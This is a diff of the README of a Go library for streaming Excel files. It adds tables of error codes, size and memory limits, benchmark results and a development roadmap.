+| | `CodeUnknownSheet` | The sheet name or index does not exist. The message lists the names. | Use a name from `Sheets`. |
+| | `CodeClosed` | You used the workbook after `Close`. | Open the workbook again. |
+| | `CodeIO` | The reader cannot read the file, or cannot copy the stream to a temporary file. | Check the path and the disk. |
+| | Plain error | A wrong option value, for example a negative `MaxSharedStringBytes` or `HeaderRow`. | Fix the option. |
+| **Convert** (`*ConvertError`, use `errors.As`) | | `Record` is the number of the CSV record or the JSON object, or 0 when there is none. Reading an `.xlsx` file can also return `*ReadError`. A full sheet returns `*SheetRowLimitError`. | |
+| | `ConvertBadOption` | A bad option value. | Fix the option. |
+| | `ConvertBadCSV` | The CSV text is not valid. | Check the file. |
+| | `ConvertBadJSON` | The JSON text is not valid. | Check the file. |
+| | `ConvertBadValue` | A value that the conversion cannot use, for example a number that JSON cannot hold (`Infinity`). | Check the file. |
+| | `ConvertFieldTooLong` | A CSV field is past the limit. Also an unclosed quote. | Check the file. |
+| | `ConvertTooManyFields` | A CSV record has more fields than the limit. | Check the file. |
+| | `ConvertRecordTooBig` | A CSV record or a JSON object is past the limit. | Check the file, or set `MaxRecordBytes` for JSON. |
+| | `ConvertTooDeep` | A JSON object has too many levels. | Check the file. |
+| | `ConvertUnknownKey` | A JSON object has a key that the first object does not have. The error has the object number. | Set `ObjectColumns`, or set `ExtraKeys` to `ExtraKeysIgnore`. |
+| **Pictures** (`*ImageError`, with `Code`, `Message` and `Err`) | | | |
+| | `CodeBadImage`, `CodeUnsupportedImage`, `CodeImageTooLarge`, `CodeImageSource` | A bad picture. These codes are about one picture, and `IsSingleImage()` is true. The writer skips it. With `OnImageError: xlsx.ImageErrorStop`, the export stops. | Fix the picture, or use `ImageErrorSkip`. |
+| | `CodeTooManyImages`, `CodeTooManyImageFiles`, `CodeImageTotalTooLarge`, `CodeTooManyEntries` | A workbook limit. The export always stops, also with `ImageErrorSkip`. | Use fewer or smaller pictures. See [Limits](#limits). |
+| **Charts** (`*ChartError`, with `Code` and `Message`) | | `Error()` starts with `xlsx: `. A chart error stops the export. The writer removes the partial file, and each later call fails, also `Close`. You cannot skip a bad chart and continue. | |
+| | `CodeBadRange` | A range is not a column or a range of one row or one column, or it is outside the sheet. Also a key that the data sheet does not have. Also a key that the writer did not store (key limit). Also a key in more than one column, or a key that shares its column with a different key. | Use a column letter or a range. |
+| | `CodeBadSheet` | `DataSheet` does not exist. | Write the data sheet first. |
+| | `CodeBadOption` | A wrong value, for example an unknown `Type`, a text of more than 255 characters, or a color that is not `#RRGGBB`. | Fix the option. |
+| | `CodeTooManySeries` | More than 255 series, or a pie chart without exactly one series. | Use fewer series. |
+| | `CodeTooManyCharts` | More than 64 charts on a sheet, or 4,096 in a workbook. | Use fewer charts. |
+| **Writer** | | | |
+| | `ErrSheetRowLimit`, `*SheetRowLimitError` | A sheet gets more rows than `MaxRows`. The error has the fields `Limit` and `Rows`. | Start a new sheet with `AddSheet` before the limit. For the conversions, set `SheetOverflow` to `OverflowNewSheet`. |
+| | `ErrNoTable` | `Convert` gets HTML without a table. | Check the HTML. |
+| | `ErrExportStopped` | A reader of the output gets this error when `Abort` has no cause. | |
+| | `*WorkbookLimitError` | `AddSheet` would make a file with more zip entries than the reader opens. The code is `LIMIT`. | Use fewer sheets, pictures or charts. |
+| | Plain error | A value past an Excel limit. Examples: a style, a number format, a column, a merged cell, a formula, a link, a list, a sheet name and an array range. | See [Limits](#limits). |
 
-Put CSS in the `style` attribute of `<td>`, `<th>` or `<tr>`. A style on a cell has priority over the style on its row.
-
-| CSS property | Values |
-|---|---|
-| `background-color`, `background` | `#rgb`, `#rrggbb`, `rgb()`, `rgba()`, color names such as `red` |
-| `color` | The same values as `background-color` |
-| `font-size` | A size in pixels, for example `14px` |
-| `font-weight` | `bold`, `normal`, or a number. 600 or more is bold. |
-| `text-align` | `left`, `center`, `right` |
-| `border` | For example `1px solid #333333` |
-| `border-color` | A color |
-| `border-style` | `thin`, `medium`, `thick`, `none`, `solid`, `hidden` |
-
-Classes: `text-left`, `text-center`, `text-right`, `bold`, `font-bold`, `font-normal`, `border-none`.
-
-The default style is Calibri 11, centered text that goes on more than one line when necessary, thin borders and no fill. Excel shows its gridlines. Set `BackgroundColor` or the CSS `background-color` to fill a cell. The values `none` and `transparent` also give no fill.
-
-## Merged cells
-
-- `colspan` and `rowspan` become merged cells in Excel.
-- A `rowspan` can continue from one `WriteChunk` call to the next. You can split the pages at any row.
-- A `rowspan` that goes past the last row stops at the last row.
-- A row with no cells is not written. For an empty row, write one empty cell: `xlsx.Row{Cells: []xlsx.Cell{{}}}`.
-
-## Sheet layout
-
-```go
-writer, err := xlsx.NewWriter(output, xlsx.Options{
-	FreezeRows:   1,
-	AutoFilter:   true,
-	MaxRowHeight: 120,
-	Columns: []xlsx.Column{
-		{Width: 30, VerticalAlign: "top"},
-		{Width: 40, Wrap: xlsx.WrapOff},
-	},
-})
-if err != nil {
-	return err
-}
-if _, err := writer.Close(); err != nil {
-	return err
-}
-```
-
-| Field | Default | What it does |
-|---|---|---|
-| `Columns` | none | Settings for each column, from column A. `Width` is the width in characters, from more than 0 to 255. `0` gives no width. `Wrap: xlsx.WrapOff` keeps the text on one line, and the text does not make the row higher. `VerticalAlign` is `"top"`, `"center"` or `"bottom"`. |
-| `ColumnWidths` | none | The width of each column, from column A. A `Width` in `Columns` replaces the same entry. |
-| `FreezeRows` | `0` | The number of top rows that stay on the screen when you scroll. Use the number of header rows. |
-| `AutoFilter` | `false` | Adds filter buttons to the last header row. The filter covers all columns and all rows of the sheet. |
-| `MaxRowHeight` | `409.5` | The maximum row height in points, from 15 to 409.5. `0` gives the default. |
-
-For a new sheet, use `WithColumns`, `WithColumnWidths`, `WithFreezeRows`, `WithAutoFilter` and `WithMaxRowHeight` in `AddSheet`. If you call `AddSheet` before the first row, the first sheet keeps the fields of `Options` that `AddSheet` does not set. `WithAutoFilter(false)` and `WithFreezeRows(0)` turn off the fields of `Options`.
-
-Row height:
-
-- Without `Columns` and `ColumnWidths`, the writer counts 30 characters for each line.
-- With `Columns` or `ColumnWidths`, the writer uses the width of each column. A text of 100 characters in a column with a width of 20 gets 5 lines. Each line break in the text starts a new line. A column without a width uses the Excel default width of 8.43.
-- A cell with `WrapOff`, or with the CSS `white-space: nowrap`, has one line.
-- The style of a cell has priority over the settings of its column. `Style.Wrap` and `Style.VerticalAlign` set the same values for one cell. The CSS properties `white-space` and `vertical-align` set them in HTML.
+When a method of the writer returns an error, the writer stops the export. The next calls return an error. The command line has the exit codes 0 (done), 1 (conversion error) and 2 (usage error).
 
 ## Limits
 
-- **1,048,576 rows in each sheet**, with the header. More rows cause a `SheetRowLimitError`. Start a new sheet with `AddSheet` before the limit.
-- **Column widths** come from the first 1,000 rows. Change this number with `WidthSampleRows`, or set each width with `ColumnWidths`. The writer holds these rows in memory. It stops at 131,072 cells or at 1,048,576 characters of text, when this comes before the row limit. The widths then come from the rows that it holds. A sample of this size uses 35 MB at most.
-- **Cell text** stops at 32,767 characters. This is the Excel limit for one cell. The HTML reader keeps only these characters.
-- **16,384 columns in each sheet.** A `colspan` that goes past the last column stops at column XFD. A cell that starts after column XFD causes an error.
-- **65,490 different cell styles.** More styles cause an error, because Excel cannot open the file. Use fewer different colors, fonts, borders, alignments or number formats.
-- **255 characters in a number format.** A longer format causes an error.
-- **1,048,576 merged cells in each sheet.** Merged cells use 12 bytes each, until the sheet is complete. More merged cells cause an error. Use fewer `colspan` and `rowspan` cells, or start a new sheet with `AddSheet`.
-- **8,192 characters in a formula, 255 in a link, 255 in a dropdown list.** A longer text causes an error. A dropdown list from `ListFormula` has the formula limit.
-- **Pictures:** PNG, JPEG and GIF only. A picture has 16 MiB at most. The different pictures have 1 GiB at most. A workbook has 10,000 different pictures and 100,000 pictures at most. All limits are options. A workbook has at most 20,000 zip entries and 4,096 sheets, because the reader of this library refuses a bigger file. The output has 4,294,967,295 bytes at most. A zip entry has the same limit. More causes a `*WorkbookLimitError` with the code `LIMIT`.
-- **Charts:** 255 series for each chart, 64 charts for each sheet and 4,096 for each workbook. See [Charts](#charts).
-- **The reader gives cell values, and formulas with `Formulas`.** It gives no styles, images or charts. See [Read files](#read-files) for the reader limits.
-- **The reader opens `.xlsx` files, Excel 97-2003 `.xls` files (BIFF8) without a password, HTML tables, SpreadsheetML 2003 files and tab-separated text.** Excel 5.0 and 95 files, Excel 2.x to 4.x files and password files cause an error. An `.xls` sheet has 65,536 rows and 256 columns. The text readers have the limits in [Read HTML tables, SpreadsheetML and tab-separated text](#read-html-tables-spreadsheetml-and-tab-separated-text).
-- **No writer for `.xls`.** The library writes `.xlsx` files only.
+| What | Limit | Set with | Past the limit |
+|---|---|---|---|
+| **Writer** | | | |
+| Rows in each sheet, with the header | 1,048,576 | `MaxRows` (lower only) | `*SheetRowLimitError` |
+| Columns in a row | 16,384 | fixed | A `colspan` stops at column XFD. A cell that starts after it causes an error. |
+| Text in a cell | 32,767 characters | fixed | The writer keeps the first 32,767 characters. The HTML reader keeps only these characters. |
+| Different cell styles in a file | 65,490 | fixed | Error |
+| Number format | 255 characters | fixed | Error |
+| Merged cells in a sheet | 1,048,576 | fixed | Error |
+| Formula | 8,192 characters | fixed | Error |
+| Link (the limit of `HYPERLINK` in Excel) | 255 characters | fixed | Error |
+| Dropdown list items | 255 characters, no comma in an item | fixed | Error |
+| `ListFormula` | 8,192 characters | fixed | Error |
+| Array formula range | 1,048,576 cells | fixed | Error |
+| Column width | more than 0, at most 255 | `Columns`, `ColumnWidths` | Error |
+| Row height | 15 to 409.5 points | `MaxRowHeight` | |
+| Width sample | 1,000 rows, 131,072 cells, 1,048,576 characters. 35 MB at most. | `WidthSampleRows`, `ColumnWidths` | The widths come from the rows that the writer holds. |
+| Sheet name | 1 to 31 characters, no `[ ] : * ? / \`, no `'` at the start or the end, not "History". No control character, lone surrogate, U+FFFE or U+FFFF. | | Error from `AddSheet` or `Options.SheetName` |
+| Sheets in a workbook | 4,096 | fixed | `*WorkbookLimitError` with the code `LIMIT` |
+| Zip entries in the output | 20,000 | fixed | `*ImageError` `CodeTooManyEntries`, `*WorkbookLimitError` |
+| Size of the output, size of a zip entry | 4,294,967,295 bytes | fixed | `*WorkbookLimitError` with the code `LIMIT` |
+| **Pictures** | | | |
+| One picture | 16 MiB, at most 4,000,000,000 bytes | `MaxImageBytes` | Skip, or `CodeImageTooLarge` |
+| Pictures in a workbook (with skipped pictures) | 100,000 | `MaxImages` | `CodeTooManyImages` |
+| Different pictures | 10,000, at most 60,000 | `MaxImageFiles` | `CodeTooManyImageFiles` |
+| Bytes of the different pictures | 1 GiB, at most 4,000,000,000 | `MaxImageTotalBytes` | `CodeImageTotalTooLarge` |
+| Text of the different HTML `src`, file paths and data URIs | 4 MiB | fixed | |
+| **Charts** | | | |
+| Series in a chart | 255. A pie chart has exactly 1. | fixed | `CodeTooManySeries` |
+| Charts | 64 on a sheet, 4,096 in a workbook | fixed | `CodeTooManyCharts` |
+| Chart size, offset | 1 to 65,535 pixels, 0 to 65,535 pixels | `Width`, `Height`, `OffsetX`, `OffsetY` | `CodeBadOption` |
+| Title texts | 255 characters (UTF-16 units) | fixed | `CodeBadOption` |
+| Stored `Key` names of finished sheets | 1,048,576 units (the length in UTF-16 units plus 32 for each key) | fixed | `CodeBadRange` |
+| **Reader, all formats** | | | |
+| Source size | no limit | `WithMaxSourceBytes` | `CodeLimit` |
+| Bytes inflated or read | no limit | `WithMaxUncompressedBytes` | `CodeLimit` |
+| Text given out | no limit | `WithMaxTextBytes`, `WithMaxTextChars` | `CodeLimit` |
+| Cell slots given out | no limit | `WithMaxCells` | `CodeLimit` |
+| Shared strings | 256 MiB (268,435,456 bytes) | `MaxSharedStringBytes` | `*ReadError` |
+| Cell styles, number formats | 1,000,000, 65,536 | fixed | `*ReadError` |
+| Sheets, relationships | 4,096, 8,192 | fixed | `CodeLimit` |
+| Sheet name, relationship attribute | 1,024 bytes, 4,096 bytes | fixed | `CodeLimit` |
+| Zip entries, a zip entry name | 20,000, 1,024 bytes | fixed | `*ReadError` |
+| One zip entry | the declared size | fixed | The reader stops when it inflates past the size. |
+| XML token | 1,048,576 bytes | fixed | `*ReadError` |
+| XML nesting | 256 levels | fixed | `CodeLimit` |
+| One row | 16,384 cells, 64 MiB of text | fixed | `*ReadError` |
+| Shared formula masters | 65,536, 32 MiB | fixed | `CodeLimit` |
+| Formula text | 8,192 (`.xlsx`), 32,768 (SpreadsheetML R1C1). The unit is the UTF-16 code unit. | fixed | `CodeLimit` |
+| **Reader, `.xls`** | | | |
+| Sheet size | 65,536 rows, 256 columns | format | `CodeBadXLS` |
+| FAT sectors | 65,536 (256 KiB) | fixed | `CodeBadXLS` |
+| FAT in memory | 8 MiB (a file of 1 GiB or less), else one sector of 512 or 4,096 bytes | fixed | |
+| Sector list of the Workbook stream, visited bitset | the file size divided by 128, the file size divided by 4,096 | fixed | |
+| Directory entries | 65,536 | fixed | `CodeBadXLS` |
+| Mini stream (a Workbook stream below 4,096 bytes) | 4,095 bytes | fixed | |
+| One record | 8,224 bytes | fixed | `CodeBadXLS` |
+| Sort window | 1,024 rows (256 values each), 64 MiB of text | fixed | `CodeUnsupported` |
+| Nested substreams | 16 levels | fixed | |
+| **Reader, HTML, SpreadsheetML, tab text** | | | |
+| UTF-8 detection | 65,536 bytes | fixed | |
+| Sheets (tables or worksheets) | 4,096 | fixed | `CodeLimit` |
+| SpreadsheetML styles | 65,536 | fixed | `CodeLimit` |
+| CSS classes, `<style>` text | 4,096, 1,048,576 bytes. More classes give no hint and no error. | fixed | |
+| A tag that the reader reads | 1,048,576 bytes | fixed | `CodeLimit` |
+| XML token (text or attribute) | 1,048,576 bytes | fixed | `CodeBadXML` |
+| Attributes on a cell tag | 256 | fixed | `CodeLimit` |
+| Text of one cell | 1,048,576 bytes | fixed | `CodeLimit` |
+| Nested HTML tables | 16 levels | fixed | `CodeLimit` |
+| Cells in a row, rows in a sheet | 16,384, 1,048,576 | fixed | `CodeLimit`, `CodeBadValue` |
+| `colspan`, `rowspan` | 1,000, 65,534 | fixed | The span stops. |
+| `ss:Parent` chain | 16 steps | fixed | |
+| **Conversions** | | | |
+| A piece of the input, text that waits for the destination | 64 KiB | fixed | |
+| CSV field | 32,767 UTF-16 units (an Excel cell) | fixed | `ConvertFieldTooLong` (also for an unclosed quote) |
+| CSV record | 16,384 fields, 33,554,432 UTF-16 units of text | fixed | `ConvertTooManyFields`, `ConvertRecordTooBig` |
+| CSV delimiter detection (`"auto"`) | the first 65,536 UTF-16 units | fixed | The detection uses the characters that it has. |
+| JSON object | 16 MiB, 1,048,576 values (each `{`, `[` and `,` outside a string), 64 levels | `MaxRecordBytes` (least value 2) | `ConvertRecordTooBig`, `ConvertTooDeep` |
 
-## Memory
+- A row with "fixed" in the third column has an Excel limit or a hard limit of the library. Excel cannot open a file past an Excel limit.
+- Set the four reader limit options on a server. See [Read files from users](#read-files-from-users).
+- A workbook limit of pictures always causes an `*ImageError`, also when `OnImageError` is `ImageErrorSkip`.
+- - A chart is one more zip entry. Each sheet with charts also has a drawing and two relationship parts. The reader of this library opens at most 20,000 entries (see the table above). `CodeTooManyCharts` stops the writer before that limit, and each new sheet is also checked: `AddSheet` fails with a `*WorkbookLimitError` when the file would have more entries.
+- A row that has a cell in the last column has 16,384 slots. The time to give out a row follows the number of slots, not the size of the input.
+- The reader gives each row to your loop at once. It does not queue rows. The npm limit of 4,194,304 characters for a queue is not needed here.
+
+## Performance
+
+All tables come from one Windows 10 laptop with an AMD Ryzen 5 4600H and Go 1.27. Each number is the median of 3 runs, unless a table says one run. "Peak memory" is the peak working set of the process: the largest memory use during the action. Each table names the version of this library that it measured. The npm numbers come from Node.js 26.
+
+### Write
+
+Library version 0.13.0 and npm 0.23.0. Each row has 5 columns (a number, two texts, a decimal and a status) and the writer adds its default style to each cell. The rows and the npm numbers come from `bench/compare/run.js` of the npm package.
+
+| Rows | Library | Time | Peak memory | File size |
+|---|---|---|---|---|
+| 100,000 | npm 0.23.0 | 0.9 s | 107 MB | 3.4 MB |
+| 100,000 | **Go 0.13.0** | **0.3 s** | **23 MB** | **3.5 MB** |
+| 1,000,000 | npm 0.23.0 | 7.7 s | 134 MB | 33 MB |
+| 1,000,000 | **Go 0.13.0** | **3.0 s** | **24 MB** | **35 MB** |
+
+"Memory (peak)" is the largest memory use of the process during the export. The Go files are a little larger because the compression is the same as zlib level 5 or 6.
+
+The library compresses the sheet in a second goroutine. Thus, the HTML parser and the compression run at the same time.
+
+### Read
+
+#### Read speed of .xlsx files
+
+Library version 0.7.0, the version that added the reader. `bench/read` reads a file and prints the time and the peak memory. These numbers come from the files that `bench/compare/read.js` of the npm package makes: 5 columns, 1,000,000 rows. The first file has no shared strings. The second file comes from `exceljs` and has approximately 2,000,000 different strings. Each number is the median of 3 runs on Windows 10 (AMD Ryzen 5 4600H) with Go 1.27. The peak memory is the peak working set of the process.
+
+| File | 100,000 rows | Peak memory | 1,000,000 rows | Peak memory |
+|---|---|---|---|---|
+| Plain (no shared strings) | 0.27 s | 12 MB | 2.7 s | 15 MB |
+| Shared strings | 0.24 s | 19 MB | 2.4 s | 115 MB |
+
+#### Read speed of .xls files
+
+Library version 0.8.0, the version that added the `.xls` reader. The next numbers come from the `.xls` files that the npm script `bench/compare/read-xls.js` makes with SheetJS. They have 5 columns and 65,536 rows for each sheet (the most that the format allows), with text in LABEL records. Each number is the median of 3 runs on the same machine. The peak memory is the peak working set of the process.
+
+| File | Rows | Seconds | Peak memory |
+|---|---|---|---|
+| 1 sheet | 65,536 | 0.08 s | 12 MB |
+| 16 sheets | 1,048,576 | 1.26 s | 17 MB |
+
+#### Read speed of HTML, SpreadsheetML and tab-separated text
+
+Library version 0.9.0, the version that added these readers. The next numbers come from the files that `bench/compare/read-text.js` of the npm package makes: 10 columns, with text, numbers, dates and booleans. Each number is the median of 3 runs on the same machine.
+
+| File | Rows | Seconds | Peak memory |
+|---|---|---|---|
+| HTML table, 53.7 MB | 262,144 | 1.41 s | 13 MB |
+| HTML table, 217.2 MB | 1,048,576 | 5.63 s | 13 MB |
+| SpreadsheetML 2003, 596.6 MB | 1,048,576 | 4.95 s | 13 MB |
+
+#### Read speed of formulas
+
+Library version 0.12.0, the version that added the option `Formulas`. Without the option, the output and the speed do not change. `BenchmarkRead100k` gives the same time and the same allocations as in 0.11.0: 235.3 ms before and 230.9 ms after the change (median of 6 runs). `BenchmarkReadFormulas100k` and `BenchmarkReadFormulasOff100k` measure a read with and without the option.
+
+### Convert
+
+Library version 0.12.0. Each test has 1,000,000 rows of 5 columns (a number, three texts and a decimal). The computer is a Windows 10 laptop (AMD Ryzen 5 4600H) with Go 1.27. Each number is one run. Memory is the peak working set of the process. The input files come from `bench/compare/convert.js` of the npm package 0.22.1 (Node.js 26). Run `go run ./bench/convert OPERATION INPUT OUTPUT` to repeat it.
+
+| Conversion | Go seconds | Go peak memory | npm 0.22.1 seconds | npm 0.22.1 peak RSS |
+|---|---|---|---|---|
+| .xlsx to CSV | 3.3 | 13 MB | 7.5 | 130 MB |
+| CSV to .xlsx | 2.7 | 14 MB | 7.3 | 132 MB |
+| .xlsx to NDJSON | 3.4 | 13 MB | 8.1 | 132 MB |
+| NDJSON to .xlsx | 3.3 | 16 MB | 7.9 | 130 MB |
+
+For these inputs, the CSV and NDJSON files from .xlsx are byte for byte the same as the files of the npm package. All parts of the .xlsx files from CSV and NDJSON have the same bytes.
+
+The memory tests convert 200,000 rows in each of the 4 directions. The heap after a full garbage collection stays at 0.6 MB (.xlsx to CSV and JSON) and at 2.1 MB (CSV and JSON to .xlsx). The spread is less than 0.2 MB. In a test, the destination does not accept data. The source then stops at approximately 2,300 rows.
+
+### Pictures and charts
+
+- **Pictures** (measured with version 0.10.0). 1,000,000 rows with 10,000 different thumbnails take 4.1 s and 95 MB of peak memory. The same rows without pictures take 1.4 s and 87 MB. See `bench/images`.
+- **Charts.** A test writes 200,000 rows with 4 charts, and the heap changes by less than 4 MB. 1,000,000 rows with and without 4 charts take the same time. See `bench/charts`.
+
+### How memory stays flat
 
 Memory stays flat for any number of rows when you obey these rules:
 
@@ -1175,9 +1397,118 @@ Memory stays flat for any number of rows when you obey these rules:
 4. Call `Abort` when something fails. It removes the partial file. It also closes the output with the cause, if the output has a `CloseWithError` method, so that `Abort` does not wait for a blocked reader.
 5. Use one writer from one goroutine. The writer does not have a lock.
 
-Pictures do not use memory for their bytes. A different picture uses about 100 bytes in memory (offset, size, type, hash). The table has 10,000 entries at most. The writer also remembers each different HTML `src`, file path and data URI. This table has 4 MiB of text at most.
+The parts of memory that grow have a hard limit. See [Memory of the writer](#memory-of-the-writer) and [Limits](#limits).
 
-Merged cells and different styles are the parts of memory that grow. A merged cell uses 12 bytes, and a sheet has 1,048,576 at most, so merged cells use 12.6 MB at most. A dropdown list stays in memory until the end of the sheet: one entry for each column, 255 characters at most. A formula or a link stays in memory only while the writer writes its row. A link does not use a `<hyperlinks>` element, because this element would keep all links until the end of the sheet. `Convert` keeps all rows of the HTML in memory.
+### Memory of the writer
+
+| What | Size |
+|---|---|
+| Rows of one call | The HTML of one `WriteChunk` call, or the rows of one `WriteRows` call, stay in memory until the call is complete. |
+| XML of one long row | Pieces of 256 KiB go to the zip. |
+| Width sample | 35 MB at most, until the writer knows the widths. |
+| Merged cells | 12 bytes for each merged cell, until the sheet is complete. 12.6 MB for 1,048,576 merged cells. |
+| Different styles | One entry for each style, until the end of the file. |
+| Dropdown lists | One entry for each column, 255 characters at most, until the end of the sheet. |
+| Array formula ranges | One number for each column, 64 KiB at most. |
+| Formulas and links | Only while the writer writes the row. A link does not use a `<hyperlinks>` element, because this element would keep all links until the end of the sheet. |
+| Pictures | No picture bytes. A different picture uses about 100 bytes in memory (offset, size, type, hash). The writer also remembers each different HTML `src`, file path and data URI. Each different picture goes one time to a temporary file in `TempDir`, with mode `0600`. The anchors of a sheet go to a second temporary file. The writer removes both files when the export ends, on `Abort` and on an error. The media parts of the file use deflate level 1. |
+| Charts | A small description for each chart, until its sheet closes. |
+| `Convert` | All rows of the HTML. |
+
+### Memory of the reader
+
+The reader holds one block of 64 KiB of the sheet and one row. It reads the next block when your loop asks for the next row. These parts stay in memory until the sheet or the file ends. Each has a size and a hard limit. The limits are in [Limits](#limits). Past a limit, the reader stops with a `*ReadError`.
+
+| What | Size |
+|---|---|
+| Shared strings, until `Close()` | The text bytes and 6 bytes for each string, counted. 73.9 bytes of heap for each string of 67 bytes, measured with 100,000 strings |
+| Cell styles | 1 byte for each style |
+| Zip directory | 163 bytes for each entry, measured (20,000 entries use 3.3 MB) |
+| Sheet list and relationships | small |
+| One XML token (text, attribute) | kept only when incomplete at the end of a block |
+| One row | 64 bytes for each cell, and its text |
+| Shared formulas, only with `Formulas` | 320 bytes for each master, and its text and references, until the last row of the master |
+| One zip entry | 2 buffers of 32 KiB and the inflate state. Nothing grows |
+| All zip entries together | 1 counter |
+| Text that the workbook gives out | 1 counter |
+
+A file with many different strings needs memory for them. Set `MaxSharedStringBytes` higher only when you have the memory. The test `TestReadingManyRowsKeepsTheHeapFlat` reads 200,000 rows and checks that the heap after a garbage collection does not change.
+
+The library packs the text of a shared string. If you keep a `Text` value, you keep a chunk of approximately 64 KiB of the table. Copy the text with `strings.Clone` to avoid this.
+
+#### Memory of the reader for .xls files
+
+An `.xls` file has the same shared string, style and sheet limits. These parts are also in memory:
+
+| What | Size |
+|---|---|
+| Compound file header | 512 bytes |
+| List of FAT sectors | 4 bytes for each FAT sector |
+| FAT | the FAT, or one sector of 512 or 4,096 bytes |
+| Sector list of the Workbook stream | 4 bytes for each sector of the stream, kept after the first read |
+| Visited bitset | 1 bit for each sector, for one chain walk |
+| Directory table, only while the file opens | 26 bytes for each entry |
+| Mini stream (a Workbook stream below 4,096 bytes) | the stream, kept after the first read |
+| Read buffer | 64 KiB for each read of a sheet |
+| One record | one carry buffer of 8,228 bytes |
+| Style flags | 1 byte for each style (2 bytes while the pass runs) |
+| Custom number formats, only while the pass runs | a map |
+| Row presence | 8 KiB |
+| Sort window | 1,024 rows of 256 values, and their text |
+| Nested substreams | a counter |
+| All streams together | 1 counter |
+
+The reader walks each chain of the compound file one time and keeps the list. A seek to a sheet is an index into the list. Each chain walk has a visited bitset, so a loop in a damaged file causes `CodeBadXLS` at once. A damaged file cannot make the reader walk a chain again for each sector, for each sheet or for each `Rows` call. The work is linear in the file size. Tests count the reads for a mini stream behind a long, jumping chain, for 3,000 seeks and for 4,096 sheets. `FuzzXLS` runs mutated files through the reader. The test `TestReadingManyXlsRowsKeepsTheHeapFlat` reads 262,144 rows and checks that the heap does not change.
+
+Each sheet has a byte range in the Workbook stream. At open, the reader checks that the sheet offsets are different, inside the stream and after the end of the workbook globals. Else it stops with `CodeBadXLS`. The range of a sheet ends at the start of the next sheet in offset order, or at the end of the stream. A sheet that runs past its range causes `CodeBadXLS` when you read it. The ranges do not overlap. Thus a loop over all sheets reads each byte of the Workbook stream one time at most, also for a damaged file with 4,096 sheets. Files that Excel and SheetJS write are not affected. Set `WithMaxUncompressedBytes` to limit the total number of bytes that one workbook reads.
+
+#### Memory of the reader for HTML, SpreadsheetML and tab-separated text
+
+HTML, SpreadsheetML and tab-separated files keep these parts in memory:
+
+| What | Size |
+|---|---|
+| Sheet ranges | 16 bytes for each sheet |
+| SpreadsheetML date styles | the ids of the date styles |
+| CSS classes | a small map |
+| `rowspan` state | 64 KiB, made at the first `rowspan` |
+| One block and one token | 64 KiB and the token that is not complete |
+| One row | 64 bytes for each cell, and its text |
+
+An HTML file reads each byte at most 17 times when you read all tables (nesting of 16 levels, and the pass at open). A SpreadsheetML file reads each byte 2 times. `WithMaxUncompressedBytes` counts the bytes that the reader reads from the file in all passes. `WithMaxTextBytes` and `WithMaxTextChars` count the text. `WithMaxSourceBytes` limits the size.
+
+The tests read 262,144 rows of HTML, SpreadsheetML and tab-separated text with a 48 MB heap limit. The heap after a garbage collection does not change. Other tests read 1,000,000 tiny cells in 100,000 rows and a 50 MB `data:` URI. They read an unclosed comment, script or style of 40 MB and 100,000 nested `<div>` tags. They read an HTML row of 16,384 cells with a `rowspan` of 65,534.
+
+### Memory of the conversions
+
+Each buffer that holds input has a limit. The limits are in [Limits](#limits).
+
+| What stays in memory | Size |
+|---|---|
+| A piece of the input | 64 KiB |
+| One CSV field, one CSV record, one JSON object | Each has a limit. |
+| The start of a CSV file, for `"auto"` | The detection uses the characters that it has. |
+| The parsed fields of one JSON object | 64 bytes for each top-level key, and the text of the values. A record of 16 MiB with very many short keys can use approximately 250 MB. Set `MaxRecordBytes` lower for input that you do not trust |
+| The text that waits for the destination | 64 KiB |
+| Rows for the writer | 1 row |
+
+The reader and the writer keep their own tables. See [Memory of the reader](#memory-of-the-reader) and [Memory of the writer](#memory-of-the-writer). The buffer of a CSV record and the buffer of a JSON object shrink again after a large one. `XlsToXlsx` holds one row of the source, and the writer holds the rows of its width sample and its styles. Its output follows the number of cells in the source.
+
+### Run the benchmarks
+
+| Command | What it measures |
+|---|---|
+| `go test -run '^$' -bench Export -benchmem` | Write. |
+| `go run ./bench/read file.xlsx` | Read of an `.xlsx` file. Time and peak memory. |
+| `go test -run '^$' -bench Read -benchmem` | Read of `.xlsx` files. |
+| `go run ./bench/read /tmp/xlsx-compare-read-xls-plain-1.xls` | Read of an `.xls` file. |
+| `go test -run '^$' -bench ReadXls -benchmem` | Read of `.xls` files. |
+| `go run ./bench/read bench-html-1048576.html` | Read of an HTML file. |
+| `go run ./bench/convert OPERATION INPUT OUTPUT` | The conversions. |
+| `go run ./bench/images` | Pictures. |
+| `go run ./bench/charts` | Charts. |
+
+The write table comes from `bench/compare`. Run `go build .` in that folder, then `./compare ours write 1000000`.
 
 ## Instructions for AI agents
 
@@ -1193,6 +1524,44 @@ curl -o .claude/skills/xlsx-tools-go/SKILL.md --create-dirs https://raw.githubus
 ```
 
 Other agents can read the same file. It is a Markdown file.
+
+## Roadmap
+
+Done: the writer, the reader for `.xlsx`, `.xls` and the HTML, XML and text files with an `.xls` name, the conversions, pictures, charts and formula reading. Next: automatic column width and more input encodings, templates, `.ods` files, and more sheet features, with the same flat memory, then a speed pass and 1.0.0.
+
+```mermaid
+flowchart TB
+    subgraph p1["Phase 1: generate large Excel files"]
+        direction LR
+        done["Done<br/>Streaming writer, styles,<br/>sheets, types, Go version"] --> s1["1. Done: export gaps<br/>Formulas, links,<br/>dropdowns, objects"]
+    end
+    subgraph p2["Phase 2: read, write and convert"]
+        direction LR
+        s2["2. Done: streaming<br/>.xlsx reader"] --> s3["3. Done: CSV and JSON<br/>conversion, CLI"]
+    end
+    subgraph p3["Phase 3: sheet processing and generation"]
+        direction LR
+        s4["4. Done: .xls reader"] --> s4b["4b. Done: HTML and XML<br/>files named .xls"] --> s5["5. Done: images"] --> s6["6. Done: charts"] --> s6b["6b. Done: read formulas"] --> s6c["6c. Column width,<br/>input encodings"] --> s7["7. Fill templates"]
+        s7 --> s8["8. Read .ods"] --> s9["9. Protection, comments,<br/>conditional formats, rich text"] --> sp["Speed pass,<br/>API review"] --> s10["1.0.0"]
+    end
+    p1 --> p2 --> p3
+
+    classDef finished fill:#257de0,stroke:#257de0,color:#ffffff
+    classDef planned fill:#ffffff,stroke:#a8a8a8,color:#191919
+    class done,s1,s2,s3,s4,s4b,s5,s6,s6b finished
+    class s6c,s7,s8,s9,sp,s10 planned
+    style p1 fill:#f6f6f6,stroke:#c2c2c2
+    style p2 fill:#f6f6f6,stroke:#c2c2c2
+    style p3 fill:#f6f6f6,stroke:#c2c2c2
+```
+
+Not planned: `.xlsb` and other old formats, writing `.xls`, pivot tables, a formula calculation engine, and the browser.
+
